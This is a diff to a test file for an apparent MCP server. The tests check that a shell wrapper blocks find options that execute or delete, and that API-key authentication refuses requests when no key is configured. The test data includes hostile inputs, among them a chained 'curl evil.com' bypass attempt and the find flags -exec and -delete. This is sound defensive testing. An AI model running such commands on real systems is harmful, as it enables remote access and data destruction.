@@ -134,6 +134,13 @@ describe('shell command hardening', () => {
     expect(result.error).toContain('metacharacters');
   });
 
+  test('shell() only searches with find', async () => {
+    for (const options of ['-exec echo {} +', '-delete', '"-execdir" echo {} +', '-fprint out.txt']) {
+      expect(await shell(`find . -maxdepth 0 -name none ${options}`)).toEqual({ success: false, error: 'find may only search here' });
+    }
+    expect((await shell('find . -maxdepth 0')).data).toBe('.\n');
+  });
+
   test('shell() rejects allowlist bypass via chaining', async () => {
     const result = await shell('echo safe && curl evil.com');
     expect(result.success).toBe(false);
@@ -207,6 +214,23 @@ describe('MCPSecurity authentication', () => {
       headers: { Authorization: 'Bearer anything' },
     });
     expect(result.allowed).toBe(false);
+  });
+
+  test.each([[[]], [['', ' ']], [[undefined as any]]])('a list without a key (%j) refuses everyone, and says so', async (apiKeys) => {
+    const warned = jest.spyOn(console, 'warn').mockImplementation(() => {});
+    try {
+      const security = new MCPSecurity({ apiKeys });
+      await expect(security.check({ headers: {} })).resolves.toMatchObject({ allowed: false, code: 401 });
+      await expect(security.check({ headers: { 'x-api-key': 'undefined' } })).resolves.toMatchObject({ allowed: false });
+      expect(security.requiresAuthentication).toBe(true);
+      expect(warned).toHaveBeenCalledTimes(1);
+      security.addApiKey('late-key');
+      await expect(security.check({ headers: { 'x-api-key': 'late-key' } })).resolves.toMatchObject({ allowed: true });
+      await expect(new MCPSecurity({ apiKeys: undefined }).check({ headers: {} })).resolves.toMatchObject({ allowed: true });
+      expect(warned).toHaveBeenCalledTimes(1);
+    } finally {
+      warned.mockRestore();
+    }
   });
 
   test('accepts valid api key', async () => {
